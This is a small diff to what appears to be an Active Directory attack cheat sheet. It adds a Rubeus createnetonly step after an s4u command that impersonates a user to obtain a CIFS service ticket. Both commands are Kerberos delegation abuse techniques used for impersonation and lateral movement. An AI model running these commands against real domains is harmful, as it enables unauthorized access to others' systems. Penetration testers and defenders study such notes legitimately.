@@ -13,3 +13,10 @@
 ```
 Rubeus.exe s4u /impersonateuser:<user to impersonate> /self /altservice:cifs/<server FQDN> /user:<machine account> /ticket:<TGT of machine account> /nowrap
 ```
+
+* Then use `createnetonly` with the TGS
+
+```
+Rubeus.exe createnetonly /program:<program> /domain:<domain> /username:<username> /password:<fakepassword> /ticket:<TGS>
+```
+
